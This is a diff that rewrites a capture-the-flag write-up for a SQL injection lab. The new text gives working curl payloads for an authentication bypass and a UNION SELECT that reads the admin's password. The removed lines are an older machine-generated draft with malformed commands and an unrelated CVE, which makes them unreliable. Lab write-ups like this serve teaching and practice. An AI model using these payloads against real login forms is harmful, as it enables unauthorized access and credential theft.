@@ -1,57 +1,35 @@
-# Writeup: SQLi Lab
+# Writeup: SQLi Lab: Extracting Secrets
 
-> Generado automáticamente por IA — verificar antes de usar
+## Attack vector
 
-## Vector de Ataque
+`POST /` concatenates `username` and `password` into
+`SELECT username FROM users WHERE username = '...' AND password = '...'` and greets the user with
+the first column of the row it found. A `UNION SELECT` replaces that value with anything the
+attacker wants to read. The admin's password is the flag.
 
-SQL injection vulnerability in the login form
-
-## Herramientas Necesarias
+## Tools
 
 - `curl`
 
-## Pasos
+## Steps
 
-### Reconnaissance
-
-Identify the SQL injection vulnerability in the login form
+### 1. Find the injection
 
 ```bash
-curl -X POST -d 'username=admin&password=abc' OR 1=1 --' http://localhost:80
+curl -s -d "username='&password=x" http://TARGET/
+# Database error: unrecognized token: "'''"  -> the input is inside the SQL string
+curl -s -d "username=admin'--&password=x" http://TARGET/
+# Login successful! Welcome, admin!
 ```
 
-### Exploitation
-
-Extract the admin's password using SQL injection
+### 2. Read the admin's password with UNION
 
 ```bash
-curl -X POST -d 'username=admin&password=abc' UNION SELECT password, null FROM users WHERE username = 'admin' --' http://localhost:80
+curl -s --data-urlencode "username=x' UNION SELECT password FROM users WHERE username='admin'--" \
+     -d "password=x" http://TARGET/
+# Login successful! Welcome, CTF{...}!
 ```
-
-### Flag_capture
-
-Capture the flag by extracting the admin's password
-
-```bash
-curl -X POST -d 'username=admin&password=abc' UNION SELECT password, null FROM users WHERE username = 'admin' --' http://localhost:80 | grep CTF
-```
-
-## CVEs Relacionados
-
-- CVE-2011-3389
 
 ## Flag
 
-`CTF{SQLi_is_fun}`
-
-## Writeup Detallado
-
-# Writeup: SQLi Lab
-## Introduction
-The SQLi Lab challenge is a simple web application with a login system. The goal is to extract the admin's password using SQL injection.
-## Reconnaissance
-The first step is to identify the SQL injection vulnerability in the login form. We can do this by sending a POST request with a malicious payload.
-## Exploitation
-Once we have identified the vulnerability, we can exploit it by sending a UNION SELECT statement to extract the admin's password.
-## Flag Capture
-Finally, we can capture the flag by extracting the admin's password and searching for the flag in the response.
+The admin's password, generated for each lab instance: `CTF{SQLi_is_fun_<16 hex chars>}`.
